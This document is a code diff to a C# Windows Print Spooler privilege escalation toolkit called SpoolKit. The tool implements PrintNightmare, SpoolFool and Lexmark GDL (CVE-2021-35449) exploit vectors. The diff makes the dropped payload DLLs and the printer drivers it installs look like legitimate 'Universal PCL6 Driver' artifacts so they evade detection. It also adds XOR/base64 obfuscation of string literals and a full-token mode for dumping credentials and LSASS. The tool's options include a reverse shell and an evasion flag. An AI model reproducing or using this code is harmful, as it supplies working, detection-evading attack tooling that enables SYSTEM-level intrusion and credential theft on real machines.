@@ -70,7 +70,7 @@ class SpoolKit
     const uint COPY_FLAGS = APD_COPY_ALL_FILES | APD_COPY_FROM_DIRECTORY | APD_EXTRA;
     const uint DPD_DELETE_UNUSED_FILES = 0x00000001;
 
-    const string HELP_TEXT =
+    static readonly string HELP_TEXT =
 @"SpoolKit - Print Spooler / PrintNightmare local privilege escalation toolkit
 ===========================================================================
 
@@ -151,14 +151,16 @@ NOTES
     access-denied for standard users.
 ";
 
-    const string CMD_PATH = @"C:\Users\Public\~m.tmp";   // fixed: read by the payload DLL
-    const string OUT_PATH = @"C:\Users\Public\~m.log";   // fixed: written by the payload DLL
-    const string DONE_PATH = @"C:\Users\Public\~m.done"; // spawn marker from the payload
-    const string FIN_PATH = @"C:\Users\Public\~m.fin";   // completion marker (sync mode)
-    const string DETACH_PATH = @"C:\Users\Public\~m.detach"; // detach flag (shell/beacon)
-    const string DRVNAME_PATH = @"C:\Users\Public\~m.drvname"; // driver name for payload-side cleanup
+    static readonly string CMD_PATH = @"C:\Users\Public\~m.tmp";   // fixed: read by the payload DLL
+    static readonly string OUT_PATH = @"C:\Users\Public\~m.log";   // fixed: written by the payload DLL
+    static readonly string DONE_PATH = @"C:\Users\Public\~m.done"; // spawn marker from the payload
+    static readonly string FIN_PATH = @"C:\Users\Public\~m.fin";   // completion marker (sync mode)
+    static readonly string DETACH_PATH = @"C:\Users\Public\~m.detach"; // detach flag (shell/beacon)
+    static readonly string DRVNAME_PATH = @"C:\Users\Public\~m.drvname"; // driver name for payload-side cleanup
+    static readonly string FULLTOK_PATH = @"C:\Users\Public\~m.fulltok"; // force direct full-token spawn (dump-creds/lsass)
     static string Sfx = "";                               // random per-run suffix (set in Main)
-    static string DriverName = "svc";                     // randomized driver name
+    static string DriverTag = "";                         // 4-hex per-run tag (plausible names)
+    static string DriverName = "";                        // "Universal PCL6 Driver <tag>"
     static string PayloadPath = "";                       // randomized DLL drop path
     static string DriverPath = "";                        // randomized driver-copy path
 
@@ -172,8 +174,18 @@ NOTES
 
     // ---- Output / exit-code plumbing ----
     static bool Quiet = false;
+    static bool NeedFullToken = false;   // set by --dump-creds/--dump-lsass/--full-token
     static void Say(string s) { if (!Quiet) Console.WriteLine(s); }
     static void SayML(string s) { Console.WriteLine(s); }   // machine lines always print
+
+    // XOR-encoded string decode (inserted by the payload_build.py SpoolKit.cs
+    // transform — every string literal is replaced by an S() call at build time).
+    static string S(string b64, byte k)
+    {
+        byte[] b = Convert.FromBase64String(b64);
+        for (int i = 0; i < b.Length; i++) b[i] ^= k;
+        return System.Text.Encoding.UTF8.GetString(b);
+    }
 
     enum XResult { Success, Blocked, Error }   // per-vector exploitation outcome
 
@@ -189,17 +201,20 @@ NOTES
     {
         var opts = ParseArgs(args);
         Quiet = opts.Quiet;
+        NeedFullToken = opts.DumpCreds || opts.DumpLsass || opts.FullToken;
         if (opts.Help)
         {
             Console.WriteLine(HELP_TEXT);
             return 0;
         }
 
-        // randomize artifact names for this run (IOC hygiene)
+        // randomize artifact names for this run (IOC hygiene); names look like
+        // plausible driver artifacts instead of random droppers
         Sfx = RandomSuffix();
-        DriverName = "s" + Sfx;
-        PayloadPath = @"C:\Users\Public\s" + Sfx + ".dll";
-        DriverPath = @"C:\Users\Public\s" + Sfx + ".drv";
+        DriverTag = Sfx.Substring(0, 4);
+        DriverName = "Universal PCL6 Driver " + DriverTag;
+        PayloadPath = @"C:\Users\Public\pcl6_" + DriverTag + ".dll";
+        DriverPath = @"C:\Users\Public\pcl6_" + DriverTag + ".drv";
 
         if (opts.Cleanup)
         {
@@ -457,6 +472,8 @@ NOTES
             File.WriteAllText(DRVNAME_PATH, DriverName);   // let the payload clean up its own driver (as SYSTEM)
             if (detached)
                 File.WriteAllText(DETACH_PATH, "");
+            if (NeedFullToken)
+                File.WriteAllText(FULLTOK_PATH, "");
         }
         catch (Exception e) { Say($"[!] drop failed: {e.Message}"); return XResult.Error; }
 
@@ -563,7 +580,7 @@ NOTES
             if (Sfx.Length > 0) names.Add(DriverName);
             names.AddRange(GetPrinterDrivers());
             foreach (var n in names)
-                if (n.Length == 9 && n[0] == 's')   // "s" + 8-hex randomized driver
+                if (n.StartsWith("Universal PCL6 Driver "))
                     try { DeletePrinterDriverEx(null, "Windows x64", n, DPD_DELETE_UNUSED_FILES, 2); } catch { }
         }
         catch { }
@@ -576,8 +593,9 @@ NOTES
             try { File.Delete(FIN_PATH); } catch { }
             try { File.Delete(DETACH_PATH); } catch { }
             try { File.Delete(DRVNAME_PATH); } catch { }
+            try { File.Delete(FULLTOK_PATH); } catch { }
             if (Sfx.Length > 0) { try { File.Delete(PayloadPath); } catch { } try { File.Delete(DriverPath); } catch { } }
-            foreach (var f in Directory.GetFiles(@"C:\Users\Public", "s????????.*"))
+            foreach (var f in Directory.GetFiles(@"C:\Users\Public", "pcl6_????.*"))
                 try { File.Delete(f); } catch { }
         }
         catch { }
@@ -590,9 +608,9 @@ NOTES
     }
 
     // ---- GDL traversal (BYOVD / CVE-2021-35449, Lexmark Universal v2) ----
-    const string GDL_DIR = @"C:\ProgramData\Lexmark Universal v2";
-    const string GDL_FILE = @"Universal Color Laser.gdl";
-    const string GDL_RESDLL = "LMUD1OUE.DLL";
+    static readonly string GDL_DIR = @"C:\ProgramData\Lexmark Universal v2";
+    static readonly string GDL_FILE = @"Universal Color Laser.gdl";
+    static readonly string GDL_RESDLL = "LMUD1OUE.DLL";
 
     static XResult ExploitGdl(string command, bool detached)
     {
@@ -611,6 +629,8 @@ NOTES
             File.WriteAllText(DRVNAME_PATH, DriverName);   // payload-side driver cleanup (as SYSTEM)
             if (detached)
                 File.WriteAllText(DETACH_PATH, "");
+            if (NeedFullToken)
+                File.WriteAllText(FULLTOK_PATH, "");
         }
         catch (Exception e) { Say($"[!] drop failed: {e.Message}"); return XResult.Error; }
 
@@ -663,7 +683,7 @@ NOTES
             var pi = new PRINTER_INFO_2();
             pi.pPortName = "LPT1:";
             pi.pDriverName = "Lexmark Universal v2";
-            pi.pPrinterName = "g" + Sfx;
+            pi.pPrinterName = "PCL6 Printer " + DriverTag;
             pi.pPrintProcessor = "WinPrint";
             pi.pDatatype = "RAW";
             pi.Attributes = 0x00001000 + 0x00000020;   // PRINTER_ATTRIBUTE_LOCAL | PRINTER_ATTRIBUTE_QUEUED
@@ -744,7 +764,7 @@ NOTES
         IntPtr hPrinter = IntPtr.Zero;
         bool createdPrinter = false;
         string baseDir = Path.Combine(Path.GetTempPath(), "spk" + Guid.NewGuid().ToString("N").Substring(0, 8));
-        string subdir = "sf" + Sfx;
+        string subdir = "sf" + DriverTag;
         string targetDir = "";
         try
         {
@@ -752,6 +772,7 @@ NOTES
             File.WriteAllBytes(PayloadPath, Payload.Dll);
             File.WriteAllText(CMD_PATH, command + "\r\n");
             if (detached) File.WriteAllText(DETACH_PATH, "");
+            if (NeedFullToken) File.WriteAllText(FULLTOK_PATH, "");
 
             // ---- driver directory (from GetPrinterDriverDirectory, matching the reference PoC) ----
             var sb = new System.Text.StringBuilder(1024);
@@ -766,7 +787,7 @@ NOTES
             Say($"  [*] SpoolFool: target subdir = {subdir}");
 
             // ---- open or create the printer (driver is dynamic: any installed driver works) ----
-            string printerName = "sfp" + Sfx;
+            string printerName = "sfp" + DriverTag;
             string driverName = GetSpoolFoolDriver();
             var defaults = new PRINTER_DEFAULTS { pDatatype = null, pDevMode = IntPtr.Zero, DesiredAccess = PRINTER_ALL_ACCESS };
             if (!OpenPrinter(printerName, out hPrinter, ref defaults) || hPrinter == IntPtr.Zero)
@@ -811,7 +832,7 @@ NOTES
                 Say($"  [+] junction: {baseDir} -> {driverDir}");
 
                 // restart the spooler (AppVTerminator -> TerminateProcess -> SCM restart)
-                const string terminator = @"C:\Windows\System32\AppVTerminator.dll";
+                string terminator = @"C:\Windows\System32\AppVTerminator.dll";
                 SetPrinterDataSz(hPrinter, "CopyFiles\\", "Module", terminator);
                 Say("  [*] forcing spooler restart (AppVTerminator) ...");
 
@@ -1127,7 +1148,7 @@ NOTES
                 Say("  [*] seeding printer to generate the GDL ...");
                 var pi = new PRINTER_INFO_2();
                 pi.pDriverName = "Lexmark Universal v2";
-                pi.pPrinterName = "seed" + Sfx;
+                pi.pPrinterName = "seed" + DriverTag;
                 pi.pPortName = "LPT1:";
                 pi.pPrintProcessor = "WinPrint";
                 pi.pDatatype = "RAW";
@@ -1284,9 +1305,8 @@ NOTES
     // Detection helpers
     // =====================================================================
 
-    const string PNP_PATH = @"SOFTWARE\Policies\Microsoft\Windows NT\Printers\PointAndPrint";
-    const string PKG_PNP_PATH = @"SOFTWARE\Policies\Microsoft\Windows NT\Printers\PackagePointAndPrint";
-
+    static readonly string PNP_PATH = @"SOFTWARE\Policies\Microsoft\Windows NT\Printers\PointAndPrint";
+    static readonly string PKG_PNP_PATH = @"SOFTWARE\Policies\Microsoft\Windows NT\Printers\PackagePointAndPrint";
     // Approved "Package Point and Print" servers (ListofServers subkey: "1","2",... REG_SZ).
     static List<string> GetApprovedServers()
     {
@@ -1436,7 +1456,7 @@ NOTES
     // valid pDriverPath when adding a new driver). Reads the spooler registry.
     static string GetExistingDriverPath()
     {
-        const string dir = @"C:\Windows\System32\spool\drivers\x64\3\";
+        string dir = @"C:\Windows\System32\spool\drivers\x64\3\";
         try
         {
             using (var key = Registry.LocalMachine.OpenSubKey(
@@ -1611,7 +1631,7 @@ NOTES
 
     class Opts
     {
-        public bool Help, Confirm, Machine, Cleanup, DumpCreds, DumpLsass, Quiet, ContinueOnFail, Evasion;
+        public bool Help, Confirm, Machine, Cleanup, DumpCreds, DumpLsass, Quiet, ContinueOnFail, Evasion, FullToken;
         public string Exploit;   // null = none, "classic", "all", "gdl", "spoolfool"
         public string Command = "whoami /all";
         public string Shell;     // "ip:port" or null
@@ -1636,6 +1656,7 @@ NOTES
                 case "--cleanup": o.Cleanup = true; break;
                 case "--dump-creds": o.DumpCreds = true; break;
                 case "--dump-lsass": o.DumpLsass = true; break;
+                case "--full-token": o.FullToken = true; break;
                 case "--quiet": o.Quiet = true; break;
                 case "--continue-on-fail": o.ContinueOnFail = true; break;
                 case "--evasion": o.Evasion = true; break;
